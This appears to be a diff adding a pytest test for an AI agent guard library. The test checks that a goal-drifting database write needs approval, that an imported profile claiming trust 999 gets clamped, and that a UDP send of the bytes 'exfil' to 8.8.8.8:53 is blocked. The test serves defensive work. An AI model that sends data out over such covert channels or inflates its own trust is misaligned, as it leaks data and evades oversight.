@@ -461,3 +461,51 @@ def test_native_core_auto_rebuild_from_source(tmp_path: Path, monkeypatch: pytes
     assert rebuilt is True
     out_bin = fake_pkg / nb._lib_filename()
     assert out_bin.is_file() and out_bin.stat().st_size > 10_000
+
+async def test_audit_fixes_privilege_before_goal_cc_and_udp_env_hooks(tmp_path: Path) -> None:
+    import math
+    import socket
+    import threading
+
+    embedder = OfflineFastEmbedder()
+    cal = await IntentGuardCore.auto_calibrate(embedder, GuardConfig(state_file=None))
+    router = AdaptiveToolRouter(embedder, cfg=cal.config)
+    router.apply_config(cal.config)
+    guard = router.guard
+
+    assert router.code_guardian.min_goal_cos == max(0.15, round(0.30 * (1.0 - cal.config.max_semantic_drift), 4))
+    assert router.code_guardian.min_conscience_cos == min(0.0, round(-0.20 + cal.config.min_harmony_threshold, 4))
+
+    sid = "priv_before_cc"
+    await guard.set_session_goal(sid, "Помощь по сортировке массивов и алгоритмам")
+    await guard.reset_session(sid, new_trust=0.30)
+    v_priv, _ = await guard.check(
+        StepTelemetry(
+            sid,
+            "Давай честно разберём сортировку графов и запишем результат в базу",
+            "Конечно, давай честно разберём сортировку графов и запишем результат.",
+            tools=[ToolInvocation(name="db_write", arguments="Давай честно разберём сортировку графов и запишем результат в базу")],
+        )
+    )
+    assert v_priv == ActionVerdict.NEED_APPROVAL
+
+    guard.import_profile({"session_id": "clamped_prof", "trust": 999.0, "axes": {"D_directness": float("nan")}})
+    assert guard.get_session_trust("clamped_prof") == 1.0
+    assert math.isfinite(guard.get_profile("clamped_prof").axes_ema["D_directness"])
+
+    vm_loop = asyncio.new_event_loop()
+    vm_thread = threading.Thread(target=vm_loop.run_forever, daemon=True)
+    vm_thread.start()
+    try:
+        with RuntimeMonitoringGuard(guard=guard, loop=vm_loop):
+            with WatchContext(session_id=sid, prompt="Сортировка массива"):
+                sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+                try:
+                    with pytest.raises(PermissionError):
+                        sock.sendto(b"exfil", ("8.8.8.8", 53))
+                finally:
+                    sock.close()
+    finally:
+        vm_loop.call_soon_threadsafe(vm_loop.stop)
+        vm_thread.join(timeout=2.0)
+        vm_loop.close()
